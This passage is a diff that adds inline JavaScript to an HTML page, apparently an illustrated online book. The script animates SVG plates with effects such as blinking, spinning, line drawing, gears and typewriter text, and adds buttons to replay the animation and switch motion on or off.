+    blink:function(o,svg,E){o.ids.forEach(function(i,k){run(E[i],[{opacity:1},{opacity:.2},{opacity:1}],{duration:(o.d||1.3)*1000,delay:(o.b||0)*1000+k*150,iterations:Infinity,easing:'ease-in-out'});});},
+    evap:function(o,svg,E){o.ids.forEach(function(i){run(E[i],[{opacity:1},{opacity:1,offset:.25},{opacity:.12,offset:.7},{opacity:.12,offset:.85},{opacity:1}],{duration:(o.d||4)*1000,delay:(o.b||0)*1000,iterations:Infinity});});},
+    spin:function(o,svg,E){o.ids.forEach(function(i){run(E[i],[{transform:about(E[i],'rotate(0deg)')},{transform:about(E[i],'rotate(360deg)')}],{duration:(o.d||4)*1000,iterations:Infinity,composite:'add'});});},
+    bob:function(o,svg,E){o.ids.forEach(function(i,k){run(E[i],[{transform:'translateY(0px)'},{transform:'translateY(-5px)'},{transform:'translateY(0px)'}],{duration:(o.d||2.2)*1000,delay:(o.b||0)*1000,iterations:Infinity,easing:'ease-in-out',composite:'add'});});},
+    slide:function(o,svg,E){
+      var m='translate('+o.by[0]+'px,'+o.by[1]+'px)',z='translate(0px,0px)';
+      o.ids.forEach(function(i){run(E[i],[{transform:z,offset:0},{transform:z,offset:.2,easing:'ease-in-out'},{transform:m,offset:.42},{transform:m,offset:.75,easing:'ease-in-out'},{transform:z,offset:.97},{transform:z,offset:1}],{duration:(o.d||4)*1000,delay:(o.b||0)*1000,iterations:Infinity,composite:'add'});});
+    },
+    pop:function(o,svg,E){var k=0;o.sets.forEach(function(set){set.forEach(function(i){run(E[i],[{opacity:0,transform:about(E[i],'scale(.4)')},{opacity:1,transform:about(E[i],'scale(1)')}],{duration:550,delay:((o.b||0)+k*(o.d||.35))*1000,easing:POP,fill:'backwards',composite:'add'});});k++;});},
+    lines:function(o,svg,E){o.ids.forEach(function(i,k){run(E[i],[{opacity:0},{opacity:1}],{duration:450,delay:((o.b||0)+k*(o.d||.45))*1000,fill:'backwards',easing:'ease-out'});});},
+    draw:function(o,svg,E){o.ids.forEach(function(i,k){
+      var l=0;try{l=E[i].getTotalLength()}catch(e){}if(!l)return;
+      run(E[i],[{strokeDasharray:l+' '+l,strokeDashoffset:l},{strokeDasharray:l+' '+l,strokeDashoffset:0}],{duration:1400,delay:((o.b||0)+k*(o.d||.4))*1000,fill:'backwards',easing:'ease-in-out'});});},
+    gx:function(o,svg,E){grow(o,E,'left','scaleX');},
+    gy:function(o,svg,E){grow(o,E,'bottom','scaleY');},
+    scan:function(o,svg,E,L){
+      var r=o.at,h=o.dir==='h',s=mk('rect',{x:r[0],y:r[1],width:h?3:r[2],height:h?r[3]:3,rx:1.5},L);
+      s.style.fill=COL[o.c||'b'];
+      var m=h?'translateX('+(r[2]-3)+'px)':'translateY('+(r[3]-3)+'px)';
+      run(s,[{transform:'none',opacity:.9},{transform:m,opacity:.9},{transform:'none',opacity:.9}],{duration:(o.d||3.6)*1000,iterations:Infinity,easing:'ease-in-out'});
+    },
+    bar:function(o,svg,E,L){
+      var r=o.at,t=mk('rect',{x:r[0],y:r[1],width:r[2],height:r[3],rx:Math.min(4,r[3]/2)},L),f=mk('rect',{x:r[0],y:r[1],width:r[2],height:r[3],rx:Math.min(4,r[3]/2)},L);
+      t.style.fill='var(--paper)';t.style.stroke='var(--ink)';t.style.strokeWidth='1.5';f.style.fill=COL[o.c||'b'];fb(f,'left');
+      var to='scaleX('+(o.to===undefined?1:o.to)+')';
+      run(f,[{transform:'scaleX(0)',offset:0},{transform:to,offset:.75,easing:'linear'},{transform:to,offset:.94},{transform:'scaleX(0)',offset:1}],{duration:(o.d||3)*1000,delay:(o.b||0)*1000,iterations:Infinity,fill:'backwards',easing:'linear'});
+    },
+    gear:function(o,svg,E,L){
+      var r=o.r||12,g=mk('g',{transform:'translate('+o.at[0]+' '+o.at[1]+')'},L),c=mk('circle',{r:r},g);
+      c.style.fill='var(--leaf)';c.style.stroke=COL[o.c||'k'];c.style.strokeWidth='5';c.style.strokeDasharray=(2*Math.PI*r/16)+' '+(2*Math.PI*r/16);
+      var q=mk('circle',{r:r*.62},g);q.style.fill='var(--leaf)';q.style.stroke=COL[o.c||'k'];q.style.strokeWidth='2.5';
+      run(c,[{transform:'rotate(0deg)'},{transform:'rotate(360deg)'}],{duration:(o.d||5)*1000,iterations:Infinity});
+    },
+    clock:function(o,svg,E,L){
+      var r=o.r||12,g=mk('g',{transform:'translate('+o.at[0]+' '+o.at[1]+')'},L),c=mk('circle',{r:r},g);
+      c.style.fill='var(--leaf)';c.style.stroke='var(--ink)';c.style.strokeWidth='2';
+      [[r*.72,1],[r*.45,12]].forEach(function(h){var l=mk('path',{d:'M0 0V'+(-h[0])},g);l.style.stroke=COL[o.c||'r'];l.style.strokeWidth='2.2';l.style.strokeLinecap='round';l.style.fill='none';
+        run(l,[{transform:'rotate(0deg)'},{transform:'rotate(360deg)'}],{duration:(o.d||3)*1000*h[1],iterations:Infinity});});
+    },
+    fall:function(o,svg,E,L){
+      var r=o.at,n=o.n||6;
+      for(var i=0;i<n;i++){
+        var c=mk('circle',{cx:r[0]+(i*.618%1)*r[2],cy:r[1],r:4.5},L);c.style.fill=COL[(o.c||'by')[i%(o.c||'by').length]];c.style.stroke='var(--ink)';c.style.strokeWidth='1.2';c.style.opacity=0;
+        run(c,[{transform:'translateY(0px)',opacity:0},{opacity:1,offset:.15},{opacity:1,offset:.85},{transform:'translateY('+r[3]+'px)',opacity:0}],{duration:(o.d||2.4)*1000,delay:i*(o.d||2.4)*1000/n,iterations:Infinity,easing:'ease-in'});
+      }
+    },
+    wave:function(o,svg,E,L){
+      var r=o.at,p='',i,w=r[2],a=r[3]/2,cy=r[1]+a,step=6;
+      for(i=0;i<=w;i+=step){var y=o.dir==='sq'?((Math.floor(i/(w/6))%2)?-a:a):Math.sin(i/w*Math.PI*4)*a;p+=(i?'L':'M')+(r[0]+i)+' '+(cy+y).toFixed(1);}
+      var e=mk('path',{d:p},L);e.style.fill='none';e.style.stroke=COL[o.c||'r'];e.style.strokeWidth='2.5';
+      var l=e.getTotalLength();
+      run(e,[{strokeDasharray:l+' '+l,strokeDashoffset:l},{strokeDasharray:l+' '+l,strokeDashoffset:0,offset:.7},{strokeDasharray:l+' '+l,strokeDashoffset:-l}],{duration:(o.d||3)*1000,iterations:Infinity});
+    },
+    ok:function(o,svg,E,L){stamp(L,o,true);},
+    no:function(o,svg,E,L){stamp(L,o,false);},
+    swap:function(o,svg,E){
+      var el=E[o.ids[0]],old=el.innerHTML,i=0,list=[el.textContent].concat(o.list);
+      undo.push(function(){el.innerHTML=old});
+      every((o.d||1.6)*1000,function(){i=(i+1)%list.length;if(i===0)el.innerHTML=old;else el.textContent=list[i];
+        run(el,[{opacity:.1},{opacity:1}],{duration:220});});
+    },
+    type:function(o,svg,E){
+      var jobs=o.ids.map(function(i){var el=E[i],h=el.innerHTML,s=el.textContent;undo.push(function(){el.innerHTML=h});return {el:el,h:h,s:s};});
+      jobs.forEach(function(j){j.el.textContent='';});
+      var k=0,c=-Math.round((o.b||0)*30),hold=0;
+      every(33,function(){
+        if(hold>0){if(--hold===0){k=0;c=0;jobs.forEach(function(j){j.el.textContent='';});}return;}
+        if(++c<1)return;
+        var j=jobs[k];
+        if(c>=j.s.length){j.el.innerHTML=j.h;k++;c=-6;if(k>=jobs.length){k=0;c=0;hold=Math.round((o.d||6)*30);}}
+        else j.el.textContent=j.s.slice(0,c)+'\u258c';
+      });
+    }
+  };
+  /* turn or scale a book part about its own middle (or an edge), on top of any transform it already has */
+  function about(el,t,side){
+    var b=el.getBBox(),x=b.x+(side==='left'?0:b.width/2),y=b.y+(side==='bottom'?b.height:b.height/2);
+    return 'translate('+x+'px,'+y+'px) '+t+' translate('+-x+'px,'+-y+'px)';
+  }
+  function fb(el,origin){el.style.transformBox='fill-box';el.style.transformOrigin=origin||'center';}
+  function grow(o,E,side,fn){
+    o.ids.forEach(function(i,k){var z=about(E[i],fn+'(0)',side),u=about(E[i],fn+'(1)',side);
+      run(E[i],[{transform:z,offset:0,easing:EASE},{transform:u,offset:.3},{transform:u,offset:.96},{transform:z,offset:1}],{duration:(o.d||5)*1000,delay:((o.b||0)+k*.25)*1000,iterations:Infinity,fill:'backwards',composite:'add'});});
+  }
+  function ring(L,x,y,r,c,b,d){
+    var g=mk('g',{transform:'translate('+x+' '+y+')'},L),o=mk('circle',{r:r},g);o.style.fill='none';o.style.stroke=COL[c];o.style.strokeWidth='3';o.style.opacity=0;
+    run(o,[{opacity:.85,transform:'scale(.6)'},{opacity:0,transform:'scale(2.2)'}],{duration:d*1000,delay:b*1000,iterations:Infinity,easing:'ease-out'});
+  }
+  function stamp(L,o,good){
+    var g=badge(L,o.at[0],o.at[1],good),T=(o.d||3.2);
+    run(g,[{opacity:0,transform:'scale(.3)',offset:0},{opacity:1,transform:'scale(1.25)',offset:.08},{opacity:1,transform:'scale(1)',offset:.13},{opacity:1,transform:'scale(1)',offset:.8},{opacity:0,transform:'scale(1)',offset:.88},{opacity:0,transform:'scale(.3)',offset:1}],{duration:T*1000,delay:(o.b||0)*1000,iterations:Infinity,fill:'backwards'});
+  }
+
+  function play(spread){
+    stopAll();
+    if(!on||!spread||spread.id==='contents')return;
+    var ops=SCENES[spread.id],svg=spread.querySelector('.plate svg');
+    if(!ops||!svg)return;
+    var E=parts(svg),L=layer(svg);
+    ops.forEach(function(o){try{OPS[o.op](o,svg,E,L)}catch(e){if(window.console)console.error('scene',spread.id,o.op,e)}});
+  }
+
+  [].forEach.call(document.querySelectorAll('.spread .plate'),function(pl){
+    if(!pl.querySelector('svg')||!SCENES[pl.closest('.spread').id])return;
+    var b=document.createElement('button');
+    b.type='button';b.className='pb-replay';b.textContent='\u21bb Replay animation';
+    b.onclick=function(){if(!on)setMotion(true);else play(pl.closest('.spread'))};
+    pl.appendChild(b);
+  });
+  var btn=document.createElement('button');btn.type='button';btn.id='pb-motion';
+  var next=document.getElementById('next');
+  if(next&&next.parentNode)next.parentNode.insertBefore(btn,next);
+  function label(){btn.textContent=on?'\u23f8 Motion on':'\u25b6 Motion off';btn.setAttribute('aria-pressed',on?'true':'false');document.documentElement.classList.toggle('pb-still',!on);}
+  function setMotion(v){on=v;try{localStorage.setItem(KEY,v?'on':'off')}catch(e){}label();if(on)play(document.querySelector('.spread.on'));else stopAll();}
+  btn.onclick=function(){setMotion(!on)};
+  label();
+  var obs=new MutationObserver(function(ms){ms.forEach(function(m){
+    if(m.target.classList.contains('on')&&!/(^|\s)on(\s|$)/.test(m.oldValue||''))play(m.target);
+  });});
+  [].forEach.call(document.querySelectorAll('.spread'),function(s){obs.observe(s,{attributes:true,attributeFilter:['class'],attributeOldValue:true});});
+  play(document.querySelector('.spread.on'));
+})();
+</script>
+<!-- pb-anim:end -->
+</body></html>
